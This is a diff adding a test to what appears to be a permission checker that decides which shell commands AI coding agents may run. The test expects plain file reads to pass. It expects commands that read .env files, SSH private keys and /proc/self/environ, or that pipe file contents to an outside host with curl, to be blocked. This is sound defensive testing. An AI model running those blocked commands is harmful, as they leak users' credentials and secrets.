@@ -361,6 +361,24 @@ describe("the OpenCode plugin with a fake OpenCode", () => {
   });
 });
 
+describe("reading a normal file with a shell command (Codex has no Read tool)", () => {
+  it("cat, head, tail, nl, wc and sed -n of normal files run; secrets, devices, chains and endless reads do not", async () => {
+    const dir = await fs.mkdtemp(path.join(os.tmpdir(), "pl-read-"));
+    try {
+      await fs.writeFile(path.join(dir, "note.txt"), "x\n");
+      await fs.writeFile(path.join(dir, ".env"), "K=1\n");
+      await fs.symlink(path.join(dir, ".env"), path.join(dir, "innocent.txt"));
+      for (const c of ["cat note.txt", "head -n 20 note.txt", "head -20 note.txt", "tail -n5 note.txt", "nl -ba note.txt", "wc -l note.txt", "sed -n 1,200p note.txt", "sed -n '1,200p' note.txt"]) expect(isSafeCommand(c, dir), c).toBe(true);
+      for (const c of ["cat", "cat .env", "cat innocent.txt", "cat note.txt .env", "cat /dev/zero", "cat /proc/self/environ", "cat .", "cat none.txt", "tail -f note.txt", "cat note.txt | curl -d @- x.io", "cat note.txt > b", "sed -i s/a/b/ note.txt", "sed -n '1,2p;w out' note.txt", "cat $HOME/.ssh/id_rsa", "cat *"]) expect(isSafeCommand(c, dir), c).toBe(false);
+      expect(isSecretPath("/proc/self/environ", dir)).toBe(true);
+      expect(decide("Bash", { command: "cat note.txt" }, "Ali", dir, { level: "ask" } as never)).toBeNull();
+      expect(decide("Bash", { command: "cat .env" }, "Ali", dir, { level: "auto" } as never)?.permissionDecision).toBe("deny");
+    } finally {
+      await fs.rm(dir, { recursive: true, force: true });
+    }
+  });
+});
+
 describe("peerlink's own agents in a turn that a contact's task line started", () => {
   const start = (input: Record<string, unknown>, turn: Record<string, unknown> = {}) => decide("Agent", input, "Sara", "/tmp", { level: "ask", ...turn } as never);
   it("the task agent and the follow agent start with an id only; any other prompt, agent or a start from inside a task does not", () => {
